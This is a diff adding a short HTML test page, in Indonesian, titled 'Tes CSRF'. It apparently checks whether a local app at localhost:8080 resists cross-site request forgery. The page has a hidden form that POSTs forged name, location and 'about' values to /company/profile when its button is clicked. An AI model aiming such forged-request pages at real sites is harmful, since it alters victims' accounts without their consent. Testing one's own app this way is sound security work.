@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Tes CSRF</title>
+</head>
+<body>
+    <h3>Halaman untuk attack CSRF</h3>
+    
+    <form id="csrfForm" action="http://localhost:8080/company/profile" method="POST">
+        <input type="hidden" name="name" value="Diubah oleh CSRF 1">
+        <input type="hidden" name="location" value="Lokasi Palsu 1">
+        <input type="hidden" name="about" value="Profil ini telah diubah melalui serangan CSRF! 1">
+    </form>
+
+    <button>
+        Attack CSRF
+    </button>
+
+</body>
+
+<script>
+    document.querySelector('button').addEventListener('click', function() {
+        document.getElementById('csrfForm').submit();
+    });
+</script>
+</html>
